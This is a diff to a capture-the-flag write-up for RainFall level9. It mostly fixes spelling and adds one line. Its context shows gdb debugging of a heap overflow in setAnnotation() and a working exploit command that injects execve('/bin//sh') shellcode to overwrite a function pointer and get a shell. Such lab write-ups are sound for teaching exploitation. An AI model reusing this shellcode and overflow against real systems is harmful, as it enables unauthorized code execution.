@@ -51,12 +51,12 @@ memcpy(0x0804a00c, "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"..., 109) = 0x0804a00c
 ```
 
 
-`setAnnotation()` receives pointer to `var1` and `av[1]` and it copies content of `av[1]` on location of `var1`. But copiying of `av[1]` is not limitted, so it can overwrite space whre lying `var2`.
-It call fucntion pointer `var2`
+`setAnnotation()` receives pointer to `var1` and `av[1]` and it copies content of `av[1]` on location of `var1`. But copying of `av[1]` is not limited, so it can overwrite space where lying `var2`.
+It call function pointer `var2`
 
 
 
-Set hook-stop to analyse heap and set breakpoints before each function call
+Set hook-stop to analyze heap and set breakpoints before each function call
 ```gdb
 (gdb) break *0x08048617
 Breakpoint 1 at 0x8048617
@@ -160,7 +160,7 @@ Continuing.
 Cannot access memory at address 0x804a000
 ```
 
-
+Exploit and log on to the next level.
 ```shell
 level9@RainFall:~$ ./level9 $(python -c "import struct; print struct.pack('I', 0x804a010) + '\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80\x31\xc0\x40\xcd\x80' + 'A'*76 + struct.pack('I', 0x804a00c)")
 $ id
